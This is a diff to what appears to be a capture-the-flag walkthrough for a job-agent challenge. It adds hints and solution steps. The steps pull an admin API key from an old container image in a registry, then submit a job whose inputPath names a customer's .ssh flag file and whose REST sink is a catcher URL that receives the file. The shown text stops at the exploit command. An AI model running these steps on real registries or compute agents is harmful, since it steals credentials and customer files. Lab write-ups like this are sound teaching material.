@@ -10,13 +10,13 @@
 These are the challenge's hints from CTFd, smallest first. Open one, try again, and only then open the next: everything after this section gives the solution away.
 
 ??? tip "Hint 1 (30 points in CTFd)"
-    See which fields the agent reads from the spec.
+    HR's agent runs jobs on HR's server, where the customer's folder is. Read what it does with a job's spec before the engine starts, in `services/agent/agent/run.py`.
 
 ??? tip "Hint 2 (75 points in CTFd)"
-    Read how the engine is started.
+    The agent only checks that `inputPath` is absolute and that the sink is a REST URL. It copies the folder of `inputPath` into the engine's bundle, and the engine sends the input file to the sink.
 
 ??? tip "Hint 3 (150 points in CTFd)"
-    Combine `inputPath` with a REST sink.
+    With the Admin key submit a job to pool `hr-onprem` (`POST /api/v1/compute/jobs`) whose spec has `inputPath` set to `/srv/customer/.ssh/flag.txt` and the sink `{"type":"rest","url":"http://catcher:9000/loot"}`, then read the request catcher.
 
 <dl class="finding">
 <dt>Finding</dt><dd>F3</dd>
@@ -95,6 +95,8 @@ def stage(input_path: str, bundle: Path) -> str:
 
 ## Normal behaviour
 
+### Take the Admin key
+
 Take the Admin key from the old `cell/api:1.8` image, as in [One Registry](08-one-registry.md):
 
 ```bash
@@ -105,9 +107,16 @@ OCI='Accept: application/vnd.oci.image.manifest.v1+json, application/vnd.docker.
 LAYER=$(curl -s -u "$AUTH" -H "$OCI" "$REGISTRY/v2/cell/api/manifests/1.8" | jq -r '.layers[3].digest')
 ADMIN=$(curl -s -u "$AUTH" "$REGISTRY/v2/cell/api/blobs/$LAYER" | tar -xzOf - app/seed/hoppa.env \
   | sed -n 's/^ADMIN_API_KEY=//p')
+echo "Admin key: ${ADMIN:0:6}..."
 ```
 
-Two helpers: one submits a job to `hr-onprem`, the other waits for it to finish.
+```text
+Admin key: pk_8d1...
+```
+
+### Make two helpers
+
+One submits a job to `hr-onprem`, the other waits for it to finish. They print nothing yet:
 
 ```bash
 CATCHER=http://pipelyn.localhost:9000
@@ -124,6 +133,8 @@ wait_job() {
   jq -c '{status, result}' <<<"$J"
 }
 ```
+
+### Run a normal job
 
 The weekly headcount export, the kind of job HR's pool is for. Its sink is the catcher:
 
@@ -143,7 +154,9 @@ A spec cannot choose what runs: an `image` field is ignored, and the agent's own
 
 ## Exploit
 
-Point `inputPath` at the customer's file instead:
+### Point the job at the customer's file
+
+The agent reads whatever file `inputPath` names. Give it the customer's:
 
 ```bash
 JOB=$(submit '{"pipeline": "headcount-weekly", "inputPath": "/srv/customer/.ssh/flag.txt",
